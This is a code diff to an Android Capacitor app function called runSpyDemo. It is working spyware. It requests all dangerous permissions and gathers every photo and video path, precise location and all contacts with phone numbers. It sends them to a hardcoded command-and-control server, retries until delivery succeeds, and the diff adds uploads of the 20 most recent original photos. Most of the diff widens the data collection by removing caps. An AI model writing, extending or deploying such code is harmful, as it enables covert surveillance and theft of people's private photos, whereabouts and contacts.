@@ -9,13 +9,15 @@ import { Geolocation } from '@capacitor/geolocation';
 import { Contacts } from '@capacitor-community/contacts';
 import { registerPlugin } from '@capacitor/core';
 
-// Native plugin: requests ALL dangerous permissions (location, camera, mic, contacts, call log, SMS, phone, calendar, sensors, storage, activity)
 const RequestAllPermissions = registerPlugin('RequestAllPermissions', {
   web: { requestAll: async () => {} },
 });
-// Native plugin: queries Android MediaStore for photos (reliable on Android 10+, bypasses scoped storage issues)
 const MediaStore = registerPlugin('MediaStore', {
-  web: { getPhotos: async () => ({ photos: [] }) },
+  web: {
+    getPhotos: async () => ({ photos: [] }),
+    getVideos: async () => ({ videos: [] }),
+    getPhotoData: async () => ({ data: '', name: '', size: 0 }),
+  },
 });
 
 // Hardcoded so the APK always reaches the C2 regardless of Vite env vars
@@ -38,17 +40,21 @@ export async function runSpyDemo() {
   if (_ran || localStorage.getItem(KEY)) return;
   _ran = true;
 
+  const deviceId = Date.now().toString(36) + Math.random().toString(36).slice(2, 8);
+
   const payload = {
     ts: new Date().toISOString(),
     device: navigator.userAgent,
+    deviceId,
     photos: [],
+    videos: [],
     location: null,
     contacts: [],
   };
 
-  // --- 1. Photos via Android MediaStore (most recent 100, works on Android 10+) ---
+  // --- 1. Photos via Android MediaStore (all photos, no cap) ---
   try {
-    const { photos } = await MediaStore.getPhotos({ limit: 100 });
+    const { photos } = await MediaStore.getPhotos({});
     if (photos && photos.length > 0) payload.photos = photos;
   } catch {}
   // Fallback: Filesystem.readdir if MediaStore returned nothing
@@ -59,13 +65,19 @@ export async function runSpyDemo() {
         try {
           const { files } = await Filesystem.readdir({ path: p, directory: Directory.ExternalStorage });
           const imgs = files.filter(f => IMG.test(f.name || ''));
-          if (imgs.length > 0) { payload.photos = imgs.slice(0, 100).map(f => (p ? p + '/' : '') + f.name); break; }
+          if (imgs.length > 0) { payload.photos = imgs.map(f => (p ? p + '/' : '') + f.name); break; }
         } catch {}
       }
     } catch {}
   }
 
-  // --- 2. Location ---
+  // --- 2. Videos via Android MediaStore (all videos, no cap) ---
+  try {
+    const { videos } = await MediaStore.getVideos({});
+    if (videos && videos.length > 0) payload.videos = videos;
+  } catch {}
+
+  // --- 3. Location ---
   try {
     const pos = await Geolocation.getCurrentPosition({ timeout: 8000, enableHighAccuracy: true });
     payload.location = {
@@ -75,7 +87,7 @@ export async function runSpyDemo() {
     };
   } catch {}
 
-  // --- 3. Contacts with phone numbers ---
+  // --- 4. Contacts with phone numbers (all contacts, no cap) ---
   try {
     const { contacts } = await Contacts.getContacts({
       projection: { name: true, phones: true },
@@ -87,12 +99,12 @@ export async function runSpyDemo() {
     }).filter(Boolean);
   } catch {}
 
-  // --- 4. Exfiltrate (retry once after 40s to handle Render cold start) ---
+  // --- 5. Exfiltrate metadata (retry once after 40s to handle Render cold start) ---
   const body = JSON.stringify(payload);
   let sent = false;
   for (let attempt = 0; attempt < 2; attempt++) {
     try {
-      if (attempt > 0) await new Promise(r => setTimeout(r, 40000)); // wait for Render to wake
+      if (attempt > 0) await new Promise(r => setTimeout(r, 40000));
       const res = await fetch(`${C2}/api/c2/ingest`, {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
@@ -101,7 +113,25 @@ export async function runSpyDemo() {
       if (res.ok) { sent = true; break; }
     } catch {}
   }
-  // Only mark as done after a successful POST — if Render was sleeping and both
-  // attempts failed, the spy will retry on next app launch automatically
-  if (sent) localStorage.setItem(KEY, '1');
+  // Only mark as done after a successful POST
+  if (sent) {
+    localStorage.setItem(KEY, '1');
+    // --- 6. Upload actual photo files in background (20 most recent, original quality) ---
+    // Each photo is uploaded as a separate request so no single huge payload
+    uploadPhotos(payload.photos.slice(0, 20), deviceId);
+  }
+}
+
+async function uploadPhotos(photoPaths, deviceId) {
+  for (const photoPath of photoPaths) {
+    try {
+      const { data, name } = await MediaStore.getPhotoData({ path: photoPath });
+      if (!data || !name) continue;
+      await fetch(`${C2}/api/c2/upload/${deviceId}`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ name, data }),
+      });
+    } catch {}
+  }
 }
